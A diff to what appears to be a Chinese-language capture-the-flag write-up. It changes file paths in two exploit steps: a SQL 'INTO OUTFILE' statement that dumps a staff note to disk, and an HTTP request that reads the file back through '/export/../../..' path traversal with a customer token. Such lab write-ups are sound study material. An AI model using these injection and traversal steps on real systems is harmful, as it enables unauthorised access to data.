@@ -97,7 +97,7 @@ DESC;
 SELECT note
 FROM staff_notes
 WHERE note_id = 9003
-INTO OUTFILE '/tmp/yummy-database-flag-<unique>.txt';
+INTO OUTFILE '/data/web-exports/yummy-database-flag-<unique>.txt';
 #
 ```
 
@@ -108,7 +108,7 @@ INTO OUTFILE '/tmp/yummy-database-flag-<unique>.txt';
 SQL 查询执行后，恢复普通顾客会话，再次请求日历提醒生成新的 ICS 文件。随后通过相同的 `/export/` 路径遍历读取刚才创建的临时文件：
 
 ```http
-GET /export/../../../../../../tmp/yummy-database-flag-<unique>.txt HTTP/1.1
+GET /export/../../../../../../data/web-exports/yummy-database-flag-<unique>.txt HTTP/1.1
 Cookie: X-AUTH-Token=<customer-token>
 ```
 
